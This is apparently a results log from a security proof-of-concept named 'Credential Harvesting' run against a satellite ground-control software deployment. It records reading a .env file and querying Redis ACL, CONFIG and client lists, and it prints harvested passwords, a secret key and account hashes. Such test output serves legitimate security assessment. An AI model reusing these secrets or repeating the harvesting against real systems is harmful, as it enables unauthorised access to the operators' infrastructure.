@@ -1,0 +1,208 @@
+{
+  "poc_id": "POC-05",
+  "poc_name": "Credential Harvesting",
+  "mitre_attack": "T1552.001",
+  "timestamp": "2026-05-04T18:25:31.374845",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Parse .env",
+      "result": "SUCCESS",
+      "file": "/home/hostlocal/satellite/cosmos-project/.env"
+    },
+    {
+      "step": "2a",
+      "action": "ACL LIST",
+      "result": "SUCCESS",
+      "entries": 6
+    },
+    {
+      "step": "2b",
+      "action": "Redis CONFIG dump",
+      "result": "SUCCESS",
+      "sensitive_keys": [
+        "masterauth",
+        "primaryauth",
+        "requirepass",
+        "tls-auth-clients",
+        "tls-auth-clients-user",
+        "tls-client-key-file-pass",
+        "tls-key-file-pass"
+      ]
+    },
+    {
+      "step": "2c",
+      "action": "CLIENT LIST",
+      "result": "SUCCESS",
+      "clients": 16
+    },
+    {
+      "step": 2,
+      "result": "FAIL",
+      "error": "User admin has no permissions to run the 'scan' command"
+    }
+  ],
+  "credentials_found": [
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_TSDB_PASSWORD",
+      "value": "openc3questpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_REDIS_PASSWORD",
+      "value": "openc3password"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_BUCKET_PASSWORD",
+      "value": "openc3bucketpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SR_REDIS_PASSWORD",
+      "value": "scriptrunnerpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SR_BUCKET_PASSWORD",
+      "value": "scriptrunnerbucketpassword"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "OPENC3_SERVICE_PASSWORD",
+      "value": "openc3service"
+    },
+    {
+      "source": ".env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)",
+      "key": "SECRET_KEY_BASE",
+      "value": "bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection"
+    },
+    {
+      "source": "Redis ACL",
+      "key": "acl_entry",
+      "value": "user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "masterauth",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "primaryauth",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "requirepass",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients",
+      "value": "yes"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-auth-clients-user",
+      "value": "off"
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-client-key-file-pass",
+      "value": ""
+    },
+    {
+      "source": "Redis CONFIG",
+      "key": "tls-key-file-pass",
+      "value": ""
+    }
+  ],
+  "success": true,
+  "log": [
+    "[2026-05-04 18:25:31.374] ============================================================",
+    "[2026-05-04 18:25:31.374] POC-05: 憑證收集 / Credential Harvesting",
+    "[2026-05-04 18:25:31.374] ============================================================",
+    "[2026-05-04 18:25:31.374] \n[STEP 1] 搜尋 .env 檔案 / Searching for .env files...",
+    "[2026-05-04 18:25:31.374] [FOUND] .env file at: /home/hostlocal/satellite/cosmos-project/.env",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 18:25:31.374] [CREDENTIAL] SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 18:25:31.375] \n[STEP 2] 從 Redis 收集憑證 / Harvesting from Redis...",
+    "[2026-05-04 18:25:31.376] [INFO] PING denied, trying ACL WHOAMI fallback...",
+    "[2026-05-04 18:25:31.376] [SUCCESS] Connected to Redis as 'admin'",
+    "[2026-05-04 18:25:31.376] \n[STEP 2a] ACL 資訊 / ACL info...",
+    "[2026-05-04 18:25:31.376] [SUCCESS] ACL LIST (6 entries):",
+    "[2026-05-04 18:25:31.376]   user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-05-04 18:25:31.376]   user default off sanitize-payload resetchannels -@all",
+    "[2026-05-04 18:25:31.376]   user healthcheck on nopass sanitize-payload resetchannels -@all +cluster|info +ping",
+    "[2026-05-04 18:25:31.376]   user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-05-04 18:25:31.376]   user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-05-04 18:25:31.376]   user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+    "[2026-05-04 18:25:31.376] \n[STEP 2b] Redis CONFIG 敏感設定 / Sensitive config...",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: masterauth = ",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: primaryauth = ",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: requirepass = ",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: tls-auth-clients = yes",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: tls-auth-clients-user = off",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: tls-client-key-file-pass = ",
+    "[2026-05-04 18:25:31.376] [CREDENTIAL] Redis CONFIG: tls-key-file-pass = ",
+    "[2026-05-04 18:25:31.376] \n[STEP 2c] Redis 連線清單 / Client list...",
+    "[2026-05-04 18:25:31.376] [SUCCESS] 16 connected clients:",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.2:57616 name= user=openc3 cmd=hset",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.6:51302 name= user=openc3 cmd=zrevrange",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.6:51316 name= user=openc3 cmd=zrevrange",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.6:51252 name= user=openc3 cmd=ping",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.6:51276 name= user=openc3 cmd=ping",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.6:51286 name= user=openc3 cmd=ping",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.2:57574 name= user=openc3 cmd=ping",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.2:57578 name= user=openc3 cmd=ping",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.9:33766 name= user=openc3 cmd=hgetall",
+    "[2026-05-04 18:25:31.376]   addr=172.18.0.2:44186 name= user=openc3 cmd=hkeys",
+    "[2026-05-04 18:25:31.376] \n[STEP 2d] 搜尋 Redis keys 中的憑證 / Searching keys...",
+    "[2026-05-04 18:25:31.376] [FAIL] Redis connection: User admin has no permissions to run the 'scan' command",
+    "[2026-05-04 18:25:31.376] \n============================================================",
+    "[2026-05-04 18:25:31.376] [RESULT] 共發現 18 個憑證",
+    "[2026-05-04 18:25:31.376] [RESULT] 18 credentials found",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_TSDB_PASSWORD = openc3questpassword",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_REDIS_PASSWORD = openc3password",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_BUCKET_PASSWORD = openc3bucketpassword",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SR_REDIS_PASSWORD = scriptrunnerpassword",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SR_BUCKET_PASSWORD = scriptrunnerbucketpassword",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] OPENC3_SERVICE_PASSWORD = openc3service",
+    "[2026-05-04 18:25:31.376]   [.env (/home/hostlocal/satellite/poc_test/poc/../../cosmos-project/.env)] SECRET_KEY_BASE = bdb4300d46c9d4f116ce3dbbd54cac6b20802d8be1c2333cf5f6f90b1627799ac5d043e8460744077bc0bd6aacdd5c4bf53f499a68303c6752e7f327b874b96a",
+    "[2026-05-04 18:25:31.376]   [Redis ACL] acl_entry = user admin on sanitize-payload #749f09bade8aca755660eeb17792da880218d4fbdc4e25fbec279d7fe9f65d70 resetchannels -@all +@admin",
+    "[2026-05-04 18:25:31.376]   [Redis ACL] acl_entry = user openc3 on sanitize-payload #022bd57403439b2a3ec0c081cdd35d40a199bbd4ee6fc0e5113edd4fe1c10071 ~* &* -@all +@read +@write +@pubsub +@connection +@transaction +info",
+    "[2026-05-04 18:25:31.376]   [Redis ACL] acl_entry = user scriptrunner on sanitize-payload #e808c74e210256ee7cf3ec165271544167de776d526f7fa94243e5cdcc08b0c1 ~running-script* ~*script-locks ~*script-breakpoints ~*openc3_log_messages resetchannels &__anycable__ &_action_cable_internal &script-api:* -@all +@read +@write +@pubsub +@hash +@connection",
+    "[2026-05-04 18:25:31.376]   [Redis ACL] acl_entry = user svc_monitor on sanitize-payload #ac1e6c8c9a4066709d72e1751939de36c8698d402f6892360b142ee3c2cecd86 ~* &* +@all",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] masterauth = ",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] primaryauth = ",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] requirepass = ",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] tls-auth-clients = yes",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] tls-auth-clients-user = off",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] tls-client-key-file-pass = ",
+    "[2026-05-04 18:25:31.376]   [Redis CONFIG] tls-key-file-pass = ",
+    "[2026-05-04 18:25:31.376] [RESULT] POC-05 成功 / SUCCESS",
+    "[2026-05-04 18:25:31.376] ============================================================"
+  ]
+}
